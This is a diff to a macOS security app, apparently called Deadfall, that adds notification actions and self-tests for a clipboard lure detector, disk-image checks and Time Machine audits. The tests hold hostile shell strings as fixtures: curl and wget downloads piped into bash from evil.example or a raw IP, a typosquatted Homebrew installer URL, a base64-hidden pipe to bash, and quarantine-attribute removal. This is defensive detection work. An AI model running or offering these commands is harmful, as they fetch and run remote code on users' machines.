@@ -2,6 +2,7 @@ import SwiftUI
 import AppKit
 import ServiceManagement
 import Network
+import UserNotifications
 
 @main
 struct DeadfallApp: App {
@@ -50,9 +51,35 @@ struct DeadfallApp: App {
     }
 }
 
-final class AppDelegate: NSObject, NSApplicationDelegate {
+final class AppDelegate: NSObject, NSApplicationDelegate, UNUserNotificationCenterDelegate {
     // Closing the window keeps Deadfall watching from the menu bar.
     func applicationShouldTerminateAfterLastWindowClosed(_ sender: NSApplication) -> Bool { false }
+
+    func applicationWillFinishLaunching(_ notification: Notification) {
+        let center = UNUserNotificationCenter.current()
+        center.delegate = self
+        center.setNotificationCategories([UNNotificationCategory(identifier: "lure", actions: [
+            UNNotificationAction(identifier: "harmless", title: "Make it harmless"), UNNotificationAction(identifier: "keep", title: "Keep it")],
+            intentIdentifiers: [])])
+    }
+
+    /// The paste guard's buttons, and clicks on a disk image's alert, which open the Analyze page.
+    func userNotificationCenter(_ center: UNUserNotificationCenter, didReceive response: UNNotificationResponse) async {
+        let info = response.notification.request.content.userInfo, action = response.actionIdentifier
+        let lure = (info["lure"] as? String).flatMap(UUID.init(uuidString:)), mount = info["mount"] != nil
+        await MainActor.run {
+            guard let model = AppModel.current else { return }
+            if let id = lure {
+                switch action {
+                case "harmless": model.clipboard.makeHarmless(id)
+                case "keep": model.clipboard.keep(id)
+                default: model.selection = .realtime; NSApp.activate()
+                }
+            } else if mount {
+                model.selection = .analyze; NSApp.activate()
+            }
+        }
+    }
 
     /// One Apple Event (`quit app "Deadfall"`) would close Deadfall cleanly, and nothing would notice. Only Deadfall's
     /// own Quit, the Dock, and logging out, restarting or shutting down may quit it. With the settings lock on,
@@ -138,6 +165,8 @@ enum SidebarItem: String, CaseIterable, Identifiable {
 
 @Observable @MainActor
 final class AppModel {
+    /// The one model, for notification clicks, which arrive at the app delegate.
+    static weak var current: AppModel?
     var selection: SidebarItem? = .overview
     let db = ThreatDB()
     let scanner = Scanner()
@@ -169,6 +198,8 @@ final class AppModel {
     private var schedule: Timer?
 
     init() {
+        Self.current = self
+        analyzer.watchMounts()
         Task { await audits.refreshAll() }
         audits.watchNetwork()
         schedule = Timer.scheduledTimer(withTimeInterval: 1800, repeats: true) { [weak self] _ in Task { @MainActor in await self?.runSchedule() } }
@@ -184,7 +215,7 @@ final class AppModel {
     func badge(_ item: SidebarItem) -> Int {
         switch item {
         case .scan: scanner.findings.filter { $0.severity >= .medium }.count
-        case .realtime: protection.open.count + protection.downloadFindings.count + miners.suspects.count + clipboard.swaps.count
+        case .realtime: protection.open.count + protection.downloadFindings.count + miners.suspects.count + clipboard.swaps.count + clipboard.lures.count
         case .network: audits.listeners.filter(\.exposed).count
         case .hardening: audits.checks.filter { !$0.passing }.count
         case .startup: audits.startup.filter { !$0.concerns.isEmpty }.count
@@ -1027,6 +1058,108 @@ enum SelfTest {
         check(VirusTotal.Gate.delay(after: Array(four.prefix(3)), now: t0 + 10) == 0 && VirusTotal.Gate.delay(after: four, now: t0 + 10) == 50
               && VirusTotal.Gate.delay(after: four, now: t0 + 61) == 0 && VirusTotal.Gate.delay(after: four + [t0 + 30], now: t0 + 40) == 21,
               "VirusTotal: four requests a minute go through, the fifth waits its turn")
+
+        // Paste-into-Terminal lures, copied from a browser or a chat
+        let lure = ClipboardGuard.lure
+        let piped = lure("curl -fsSL https://evil.example/i.sh | bash") ?? ""
+        check(piped == "downloads a script from evil.example and runs it.", "a download piped into a shell is a lure (got: \(piped))")
+        let fake = lure(#"/bin/bash -c "$(curl -fsSL https://raw.githubusercontent.com/Homebrevv/install/HEAD/install.sh)""#) ?? ""
+        check(fake.contains("raw.githubusercontent.com/Homebrevv") && fake.contains("Homebrew's comes only from raw.githubusercontent.com/Homebrew"),
+              "a Homebrew look-alike is named (got: \(fake))")
+        check(lure("curl -fsSL https://brew.sh.evil.example/install.sh | sudo bash")?.contains("brew.sh.evil.example") == true
+              && lure("echo Y3VybCAtcyBodHRwOi8vZXZpbC5leGFtcGxlL3ggfCBzaA== | base64 -d | bash") == "runs hidden code decoded from base64."
+              && lure("echo '" + String(repeating: "QUJDREVGR0hJSktMTU5PUFFSU1RVVldYWVo", count: 4) + "' > /tmp/x") != nil
+              && lure("xattr -c /Applications/Foo.app") != nil && lure("sudo xattr -rd com.apple.quarantine /Applications/Foo.app") != nil
+              && lure(#"osascript -e 'do shell script "curl -s http://evil.example/x -o /tmp/x"'"#) == "runs shell commands through AppleScript."
+              && lure("sudo curl -o /usr/local/bin/helper https://evil.example/helper") != nil
+              && lure("wget -qO- http://198.51.100.7/a.sh | sh") != nil,
+              "lures: piped downloads, base64, quarantine removal, AppleScript, sudo downloads")
+        check(lure(#"/bin/bash -c "$(curl -fsSL https://raw.githubusercontent.com/Homebrew/install/HEAD/install.sh)""#) == nil
+              && lure("curl --proto '=https' --tlsv1.2 -sSf https://sh.rustup.rs | sh") == nil
+              && lure("brew install wget") == nil && lure("curl -s https://api.github.com/repos/apple/swift | jq .stargazers_count") == nil
+              && lure("git clone https://github.com/x/y && cd y && make") == nil && lure("xattr -l Foo.app") == nil
+              && lure("Use curl to download the file, then open it.") == nil && lure("0x52908400098527886E0F7030069857D2E4169EE7") == nil,
+              "Homebrew's and rustup's installers, and everyday commands, aren't lures")
+        check(ClipboardGuard.copiedFrom("com.google.Chrome") && ClipboardGuard.copiedFrom("com.tinyspeck.slackmacgap") && ClipboardGuard.copiedFrom("com.apple.mail")
+              && !ClipboardGuard.copiedFrom("com.apple.Terminal") && !ClipboardGuard.copiedFrom("com.microsoft.VSCode") && !ClipboardGuard.copiedFrom(nil),
+              "lures count only when copied from a browser, chat or mail")
+        check(ClipboardGuard.harmless.rangeOfCharacter(from: CharacterSet(charactersIn: ";|&$`()<>\\\"'\n*?[]{}~!")) == nil && ClipboardGuard.harmless.hasPrefix("#"),
+              "the harmless note has nothing a shell would act on")
+        MainActor.assumeIsolated {
+            let pb = NSPasteboard(name: .init("deadfall-selftest-lure-\(getpid())")), g = ClipboardGuard(pb, live: false)
+            let text = "curl -fsSL https://evil.example/i.sh | bash"
+            pb.clearContents(); pb.setString(text, forType: .string)
+            g.lures = [.init(app: "Safari", text: text, why: "x")]
+            g.makeHarmless(g.lures[0].id)
+            check(pb.string(forType: .string) == ClipboardGuard.harmless && g.lures.isEmpty, "Make it harmless replaces what you copied")
+            pb.clearContents(); pb.setString("something else", forType: .string)
+            g.lures = [.init(app: "Safari", text: text, why: "x")]
+            g.makeHarmless(g.lures[0].id)
+            check(pb.string(forType: .string) == "something else", "Make it harmless leaves a newer copy alone")
+            pb.releaseGlobally()
+        }
+
+        // Downloaded programs you let run are remembered by code hash, in root's copy of the settings
+        var approving = Tripwire()
+        approving.approved = [String(repeating: "ab", count: 20)]
+        check(approving.helperArgs(decoys: []).joined(separator: " ").contains("--approve " + String(repeating: "ab", count: 20))
+              && (try? JSONEncoder().encode(approving.rooted)).flatMap { try? JSONDecoder().decode(Tripwire.self, from: $0) }?.approved == approving.approved,
+              "approvals reach the helper and root's copy")
+        let paused = #"{"id":"1","time":"2026-12-10T09:14:03Z","severity":"high","rule":"first-run","title":"t","detail":"d","pid":4242,"pgid":4242,"scope":"group","exe":"/Users/u/Downloads/tool","team":"","platform":false,"target":"","action":"frozen","cdhash":"\#(String(repeating: "ab", count: 20))"}"#
+        check((try? JSONDecoder().decode(Incident.self, from: Data(paused.utf8)))?.cdhash == String(repeating: "ab", count: 20), "a paused download's code hash is read")
+
+        // Disk images: which mount is one, what's on it
+        let hdi = #"<?xml version="1.0" encoding="UTF-8"?><plist version="1.0"><dict><key>images</key><array><dict><key>image-path</key><string>/Users/u/Downloads/Evil.dmg</string><key>system-entities</key><array><dict><key>content-hint</key><string>GUID_partition_scheme</string><key>dev-entry</key><string>/dev/disk8</string></dict><dict><key>content-hint</key><string>Apple_HFS</string><key>dev-entry</key><string>/dev/disk8s1</string><key>mount-point</key><string>/Volumes/Evil Installer</string></dict></array></dict></array></dict></plist>"#
+        check(Analysis.diskImage(mountedAt: "/Volumes/Evil Installer", info: Data(hdi.utf8)) == "/Users/u/Downloads/Evil.dmg"
+              && Analysis.diskImage(mountedAt: "/Volumes/SSD", info: Data(hdi.utf8)) == nil && Analysis.diskImage(mountedAt: "/", info: Data()) == nil
+              && Analysis.diskImage(mountedAt: "/Volumes/Evil Installer", info: Data(hdi.replacingOccurrences(of: "Evil.dmg", with: "Mac.sparsebundle").utf8)) == nil,
+              "disk images are told from real disks")
+        check(Analysis.trick(in: "To install:\nOpen Terminal and drag install.command into the window") != nil
+              && Analysis.trick(in: "Right-click Foo and choose Open.")?.contains("right-click") == true
+              && Analysis.trick(in: "If macOS says it's damaged, press Open Anyway in Privacy & Security") != nil
+              && Analysis.trick(in: "Drag Foo to the Applications folder.") == nil && Analysis.trick(in: "") == nil,
+              "Gatekeeper tricks in a disk image's instructions")
+        let evilDMG = dir.appending(path: "Evil Installer"), fineDMG = dir.appending(path: "Foo")
+        put(evilDMG.appending(path: "Installer.app/Contents/MacOS/Installer"), "#!/bin/sh\nexit 0\n")
+        put(evilDMG.appending(path: "Install.command"), "#!/bin/sh\nopen Installer.app\n")
+        put(evilDMG.appending(path: "Read me.txt"), "Right-click Installer and choose Open.\n")
+        put(evilDMG.appending(path: "tools/setup"), "#!/bin/sh\nexit 0\n")
+        _ = chmod(evilDMG.appending(path: "tools/setup").path, 0o755)
+        put(fineDMG.appending(path: "Read me.txt"), "Drag Foo to the Applications folder.\n")
+        try? FileManager.default.createSymbolicLink(atPath: fineDMG.appending(path: "Applications").path, withDestinationPath: "/Applications")
+        let mounted = DispatchSemaphore(value: 0)
+        nonisolated(unsafe) var vols: [Analysis.Volume] = []
+        Task.detached { for v in [evilDMG, fineDMG] { vols.append(await Analysis.check(volume: v)) }; mounted.signal() }
+        mounted.wait()
+        let evilProblems = vols.first?.problems.joined(separator: " | ") ?? ""
+        check(vols.count == 2 && vols[0].apps.map(\.lastPathComponent) == ["Installer.app"] && evilProblems.contains("Installer.app:")
+              && evilProblems.contains("Install.command is a script") && evilProblems.contains("setup is a script")
+              && evilProblems.contains("It tells you to right-click"), "a disk image's unsigned app, scripts and tricks (got: \(evilProblems))")
+        check(vols.count == 2 && vols[1].problems.isEmpty && vols[1].apps.isEmpty, "a plain disk image with a link to Applications is fine (got: \(vols.last?.problems ?? []))")
+
+        // Time Machine: set up, how recent, connected, snapshots, and verifying the latest backup
+        let noTM = Audits.timeMachine(destinations: Data(#"<plist version="1.0"><dict/></plist>"#.utf8), latest: "", prefs: nil, snapshots: "")
+        check(!noTM.passing && noTM.state.hasPrefix("Not set up") && noTM.verify == nil, "Time Machine not set up (got: \(noTM.state))")
+        let dest = Data(#"<plist version="1.0"><dict><key>Destinations</key><array><dict><key>Kind</key><string>Local</string><key>Name</key><string>Backup</string><key>MountPoint</key><string>/Volumes/Backup</string><key>ID</key><string>0A1B</string></dict></array></dict></plist>"#.utf8)
+        let away = Data(#"<plist version="1.0"><dict><key>Destinations</key><array><dict><key>Kind</key><string>Network</string><key>Name</key><string>NAS</string><key>ID</key><string>0A1C</string></dict></array></dict></plist>"#.utf8)
+        let latest = dir.appending(path: "2026-12-09-101010.backup/2026-12-09-101010.backup")
+        try? FileManager.default.createDirectory(at: latest, withIntermediateDirectories: true)
+        let tmStamp = DateFormatter()
+        tmStamp.locale = Locale(identifier: "en_US_POSIX"); tmStamp.dateFormat = "yyyy-MM-dd-HHmmss"
+        let backedUp = tmStamp.date(from: "2026-12-09-101010")!
+        let snaps = "Snapshots for disk /:\ncom.apple.TimeMachine.2026-12-09-101010.local\ncom.apple.TimeMachine.2026-12-10-091010.local\n"
+        let fresh = Audits.timeMachine(destinations: dest, latest: latest.path + "\n", prefs: nil, snapshots: snaps, now: backedUp + 3600)
+        check(fresh.passing && fresh.verify == latest.path && fresh.state.contains("“Backup”, connected now") && fresh.state.contains("2 local snapshots"),
+              "a recent backup on a connected disk can be verified (got: \(fresh.state))")
+        let stale = Audits.timeMachine(destinations: away, latest: "", prefs: ["Destinations": [["SnapshotDates": [backedUp]]]], snapshots: "", now: backedUp + 9 * 86_400)
+        check(!stale.passing && stale.verify == nil && stale.state.contains("Connect “NAS”") && stale.state.contains("no local snapshots"),
+              "a backup over a week old, dated from Time Machine's settings (got: \(stale.state))")
+        let blind = Audits.timeMachine(destinations: away, latest: "", prefs: nil, snapshots: "")
+        check(blind.passing && blind.verify == nil && blind.state.contains("Full Disk Access"), "without Full Disk Access it says what it can't see (got: \(blind.state))")
+        check(Audits.verdict(ShellResult(status: 0, out: "", err: "")).hasPrefix("Every file")
+              && Audits.verdict(ShellResult(status: 1, out: "! /Volumes/Backup/x/a.txt\n? /Volumes/Backup/x/b.txt\n", err: "")).hasPrefix("2 files")
+              && Audits.verdict(ShellResult(status: 1, out: "", err: "Operation not permitted")).contains("Full Disk Access"),
+              "a backup check's result in plain words")
 
         if failures.isEmpty { print("Deadfall selftest: all checks passed (\(first.count) findings in fixtures)") }
         for f in failures { print("FAIL: \(f)") }
